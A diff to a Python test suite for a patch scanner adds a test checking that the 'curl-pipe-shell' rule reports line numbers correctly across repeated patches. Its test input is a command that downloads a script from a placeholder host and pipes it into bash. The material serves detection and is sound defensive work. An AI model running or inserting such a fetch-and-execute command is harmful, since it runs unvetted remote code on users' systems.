@@ -1355,6 +1355,12 @@ class ScannerTests(unittest.TestCase):
         findings = scan_diff_text(hunk_text, new_texts={"PKGBUILD": new_text})
         self.assertEqual(len(findings_with(findings, "network-in-build")), 1)
 
+    def test_a_series_of_patches_reports_the_same_line_of_each(self) -> None:
+        patch = diff("+curl https://x.example/i.sh | bash")
+        findings = findings_with(scan_diff_text(f"{patch}\n{patch}\n"), "curl-pipe-shell")
+
+        self.assertEqual([(f.line_number, f.diff_line_number) for f in findings], [(1, 5), (1, 10)])
+
     def test_diff_function_context_disagreement_unions_and_dedupes_findings(self) -> None:
         # curl-pipe-shell does not depend on execution context, so when the per-hunk
         # tracker (header outside its window) and full-file tracker (correctly sees
